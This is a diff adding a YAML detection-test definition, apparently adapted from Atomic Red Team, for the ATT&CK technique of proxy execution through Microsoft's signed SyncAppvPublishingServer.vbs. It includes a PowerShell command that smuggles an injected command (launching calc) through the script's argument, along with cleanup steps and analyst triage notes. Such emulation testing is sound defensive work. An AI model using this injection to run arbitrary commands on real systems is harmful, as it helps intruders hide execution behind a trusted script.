@@ -1,0 +1,69 @@
+attack_technique: T1216.002
+display_name: 'System Script Proxy Execution: SyncAppvPublishingServer'
+tactics:
+  - stealth
+description: Adversaries use the signed SyncAppvPublishingServer.vbs (App-V) to run PowerShell commands, hiding
+  them behind a Microsoft script.
+defenses:
+  - Blocking SyncAppvPublishingServer where App-V is not used.
+  - PowerShell logging of commands started by it.
+tests:
+  - id: 1b912809-85d0-4b08-9f34-f548af4b1eba
+    name: PowerShell command run through SyncAppvPublishingServer.vbs
+    description: Runs Microsoft's signed SyncAppvPublishingServer.vbs with an argument that breaks out of its PowerShell
+      command line, so PowerShell runs Start-Process calc.
+    source:
+      type: art
+      art_guid: 275d963d-3f36-476c-8bef-a2a3960ee6eb
+      art_name: SyncAppvPublishingServer Signed Script PowerShell Command Execution
+      changes: Unchanged apart from a check that the script exists (it ships with the App-V client) and a success
+        check that a calculator started; cleanup stops only calculators the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      command_to_execute:
+        description: PowerShell command to inject.
+        type: string
+        default: Start-Process calc
+    dependencies:
+      - check: if (Test-Path "C:\Windows\System32\SyncAppvPublishingServer.vbs") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: SyncAppvPublishingServer.vbs is present (App-V client)
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1216.002-calc.txt"
+        wscript.exe "C:\Windows\System32\SyncAppvPublishingServer.vbs" "`n;#{command_to_execute}"
+        $n = 0
+        for ($i = 0; $i -lt 20; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1216.002-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -lt 1) { Write-Error "no calculator started"; exit 1 }
+        Write-Output "SyncAppvPublishingServer.vbs ran the command"
+        exit 0
+    success_criteria: A calculator starts from the injected PowerShell command.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1216.002-calc.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1216.002-calc.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1216.002-calc.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1216.002-calc.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: SyncAppvPublishingServer.vbs or .exe started with arguments containing ';' or newlines, and the powershell.exe
+        it spawns running anything other than App-V publishing.
+      false_positives: App-V environments run it legitimately with server names only.
+    references:
+      - https://attack.mitre.org/techniques/T1216/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1216.002/T1216.002.yaml
